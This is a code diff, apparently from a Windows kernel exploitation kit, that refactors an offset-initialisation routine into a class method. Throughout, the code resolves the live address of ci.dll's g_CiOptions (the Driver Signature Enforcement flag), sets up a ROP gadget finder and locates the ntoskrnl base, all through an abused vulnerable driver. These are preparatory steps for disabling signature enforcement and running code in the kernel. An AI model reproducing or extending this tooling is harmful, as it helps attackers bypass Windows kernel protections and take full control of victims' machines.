@@ -1,10 +1,12 @@
 
+#include "kit.h"
 #include "offsets.h"
 #include "global.h"
 #include <stdio.h>
 #include "NtoskrnlStructs.hpp"
 #include "GadgetEngine.h"
 #include "SymbolResolver.hpp"
+
 
 #define RESOLVE_FIELD(struct_name, field_name, target_var) \
     if (!ResolveField(struct_name, field_name, offsets.target_var)) { \
@@ -22,10 +24,10 @@
     }
 
 
-bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, int other) {
+bool Kit::initoffset(char option) {
     printf("[*] Initializing Dynamic Offset Engine...\n");
 
-    if (other == 1) {
+    if (option == 'r') {
         printf("Initializating rop gadget finder...\n");
         if (offsets.GADGET_ret) {
             printf("already initialized.\n");
@@ -53,7 +55,7 @@ bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, int other) {
         return true;
     }
 
-    if (other == 0) { //init cidll
+    if (option == 'd') { //init cidll
         if (offsets.g_CiOptions) {
             printf("DSE already initialized.\n");
             return true;
@@ -71,7 +73,7 @@ bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, int other) {
 
         if (ciModuleBase) {
             if (auto sym = GetSymbolInfo(ctx, "g_CiOptions")) {
-                UINT64 ciLiveBase = getkrnlbase(driver, offsets, "ci.dll");
+                UINT64 ciLiveBase = getkrnlbase("ci.dll");
                 if (ciLiveBase) {
                     offsets.g_CiOptions = ciLiveBase + sym->rva;
                     printf("[+] g_CiOptions Live Address: 0x%llX\n", offsets.g_CiOptions);
@@ -151,7 +153,7 @@ bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, int other) {
     }
 
     // kernlbase 
-    UINT64 ntso = getkrnlbase(driver, offsets, "ntoskrnl.exe");
+    UINT64 ntso = getkrnlbase("ntoskrnl.exe");
     offsets.NTOSKRNLbase = ntso;
     printf("[+] ntoskrnl base at: 0x%llx\n", ntso);
 
